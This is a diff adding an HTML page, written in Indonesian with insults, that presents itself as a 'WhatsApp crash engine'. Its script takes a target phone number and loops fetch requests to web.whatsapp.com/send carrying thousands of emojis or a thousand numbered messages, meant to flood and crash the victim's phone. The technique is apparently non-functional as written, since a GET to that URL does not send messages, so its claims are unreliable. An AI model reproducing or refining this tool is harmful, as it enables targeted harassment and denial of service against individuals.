@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>💀 WHATSAPP CRASH ENGINE 💀</title>
+</head>
+<body>
+    <h1>🔥 CRASH HP VIA WA 🔥</h1>
+    <input type="text" id="target" placeholder="Nomor Target (62xxx)">
+    <button onclick="startCrash()">▶ START CRASH</button>
+    <button onclick="stopCrash()">⏹ STOP CRASH</button>
+    <button onclick="spamLoop()">🔄 SPAM LOOP PESAN</button>
+
+    <script>
+        let intervalId = null;
+        let loopId = null;
+
+        function startCrash() {
+            let nomor = document.getElementById('target').value;
+            if (!nomor) return alert('Isi nomor dulu GOBLOK!');
+
+            // Kirim request spam ke WhatsApp Web
+            intervalId = setInterval(() => {
+                for (let i = 0; i < 10; i++) {
+                    fetch(`https://web.whatsapp.com/send?phone=${nomor}&text=${encodeURIComponent('💀'.repeat(9999))}`, {
+                        method: 'GET',
+                        headers: { 'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' }
+                    }).catch(() => {});
+                }
+                console.log(`[🔥] SPAM KE ${nomor} LAGI JALAN!`);
+            }, 100); // Kirim tiap 0.1 detik
+
+            alert('🚀 CRASH DIMULAI! HP TARGET BAKALAN LAG NGAB!');
+        }
+
+        function stopCrash() {
+            if (intervalId) {
+                clearInterval(intervalId);
+                intervalId = null;
+                alert('⏹ CRASH DIHENTIKAN! HP TARGET SELAMAT... SEMENTARA.');
+            } else {
+                alert('❌ GA ADA YANG DIJALANKAN TOLOL!');
+            }
+        }
+
+        function spamLoop() {
+            let nomor = document.getElementById('target').value;
+            if (!nomor) return alert('ISI NOMOR DULU!!');
+
+            // Kirim 1000 pesan bertubi-tubi
+            let count = 0;
+            loopId = setInterval(() => {
+                count++;
+                fetch(`https://web.whatsapp.com/send?phone=${nomor}&text=${encodeURIComponent('🔥 CRASH LOOP ' + count + 'x 🔥')}`, {
+                    method: 'GET'
+                }).catch(() => {});
+                if (count >= 1000) clearInterval(loopId);
+            }, 50);
+            alert(`📨 1000 PESAN DIKIRIM KE ${nomor}! HP LAG ABIS!`);
+        }
+    </script>
+</body>
+</html>
